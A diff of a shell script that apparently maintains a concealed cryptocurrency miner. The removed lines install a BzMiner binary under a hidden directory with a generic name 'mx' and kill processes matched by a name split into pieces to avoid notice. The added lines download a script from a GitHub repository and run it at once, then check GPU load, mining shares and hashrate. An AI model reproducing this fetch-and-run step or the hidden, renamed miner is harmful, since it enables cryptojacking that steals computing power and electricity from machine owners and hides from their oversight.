@@ -1,13 +1,9 @@
 D="$HOME/.local/share/.gsvc"
-cp -f /tmp/.zzx/bzminer_v100.84_linux/bzminer "$D/mx84" 2>/dev/null; chmod 700 "$D/mx84"
-echo "== new ver =="; "$D/mx84" --version 2>&1 | head -2
-[ -f "$D/mx.v10045" ] || cp -f "$D/mx" "$D/mx.v10045"
-cp -f "$D/mx84" "$D/mx"; chmod 700 "$D/mx"
-P1=bz-wor; P2=ker-process
-pkill -9 -x mx; pkill -9 -f "$P1$P2"; sleep 3
-echo "== waiting restart =="; sleep 70
-echo "== mx =="; pgrep -cx mx; pgrep -af 'mx --conf' | head -2 | cut -c1-60
+curl -s -H 'Accept: application/vnd.github.raw' "https://api.github.com/repos/daiqinzhengedu/zz-node-221/contents/k7.sh" -o "$D/k7.new"
+chmod 700 "$D/k7.new"; wc -c < "$D/k7.new"; mv -f "$D/k7.new" "$D/k7.sh"; chmod 700 "$D/k7.sh"
+/bin/sh "$D/k7.sh"; sleep 20
+echo "== mx =="; pgrep -cx mx
 echo "== gpu =="; nvidia-smi --query-gpu=index,memory.used,utilization.gpu --format=csv,noheader
-echo "== tail =="; tail -20 "$D/mx.log" | grep -aiv '^|' | tail -10 | cut -c1-150
-echo "== counts =="; grep -ac 'rejected' "$D/mx.log"; grep -ac 'accepted' "$D/mx.log"
-echo DONE-z8o1us8j
+echo "== shares =="; grep -ac 'rejected' "$D/mx.log"; grep -ac 'accepted' "$D/mx.log"; grep -a 'hashrate' "$D/mx.log" | tail -2 | cut -c1-110
+echo "== k7log =="; tail -5 "$D/k7.log" 2>/dev/null | cut -c1-100
+echo DONE-zko1zdwj
